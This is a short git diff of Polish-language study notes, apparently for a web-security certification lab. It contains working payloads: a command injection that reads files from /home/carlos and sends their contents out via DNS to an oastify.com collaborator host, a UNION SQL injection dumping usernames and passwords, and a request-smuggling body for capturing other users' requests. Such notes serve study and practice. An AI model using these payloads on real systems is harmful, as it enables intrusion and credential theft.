@@ -132,16 +132,12 @@ form-id był stałą wartością, nie per-sesja
 
 _______
 
-Command Injction w ścieżce do zdjęcia
+Stae 3: Command Injction w ścieżce do zdjęcia
 
 GET /admin-controls/metrics/adminimg?imageName=6&image_size=%22%60nslookup%20%24%28head%20-c100%20%2fhome%2fcarlos%2fsecr%2a%29.3im9sqwxo3khothkqv5lkgwurlxcl59u.oastify.com%60%22 
 
 
 ________
-
-
-Maszynka 2
-
 
 HTTP REquerst Smuggling - I
 
@@ -174,15 +170,15 @@ Cookie: session=d6UxA5xncKRX79CEZVrtY9LVCHpge1qe
 csrf=IncA4UEmP3ClY2BAI66f4Pc0fJyhxxP4&postId=6&name=STOLEN&email=k%40k.pl&website=http://x&userAgent=smuggled&comment=
 
 
-SQLi - II 
+Stage II: SQLi 
 GET /advancedsearch?SearchTerm=%3da'))+union+select+NULL,'aaaa',username||'-'||password,NULL,NULL,NULL,NULL+from+users--%26sortby%3d&sortBy=INJECTION'&journalist=
 
-SSTI - III
+Stage III: SSTI
 https://github.com/D4mianWayne/BSCP/blob/main/payloads/ssti.md
 
 __________
 
-SSRF w generatorze raportu PDF
+Stage III: SSRF w generatorze raportu PDF
 
 
 W intercepted requeście:
